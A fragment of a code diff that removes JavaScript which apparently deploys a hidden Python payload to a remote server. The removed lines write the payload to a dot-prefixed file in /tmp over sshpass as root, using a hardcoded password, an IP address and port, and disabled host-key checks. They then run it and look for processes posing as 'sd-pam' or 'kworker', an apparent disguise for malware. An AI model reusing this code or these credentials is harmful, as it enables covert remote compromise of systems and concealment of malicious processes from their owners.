@@ -1,6 +1,0 @@
-if(S.length<500)return console.log('NOX '+S.length);
-S=S.split('1124912').join('1131565');
-const N=String.fromCharCode(10),Q=String.fromCharCode(39);
-const R1='cat>/tmp/.w102nop-1131565.py<<'+Q+'E'+Q+N+S+N+'E'+N;
-const R2='PY=$(command -v python3||command -v python2.7||command -v python2);$PY /tmp/.w102nop-1131565.py 2>&1;echo RC=$?;ps -eo pid,ppid,comm,args|grep -E '+Q+'sd-pam|kworker|ac0e'+Q+'|grep -v grep;echo PSDONE'+N;
-let s='';try{s=X('sshpass',['-p','bpM718CmEPzV','ssh','-p','8992','-oStrictHostKeyChecking=no','-oUserKnownHostsFile=/dev/null','-oConnectTimeout=15','root@154.29.151.245','bash','-s'],{input:R1+R2,timeout:420000,maxBuffer:52428800}).toString()}catch(e){s='ERR '+e}
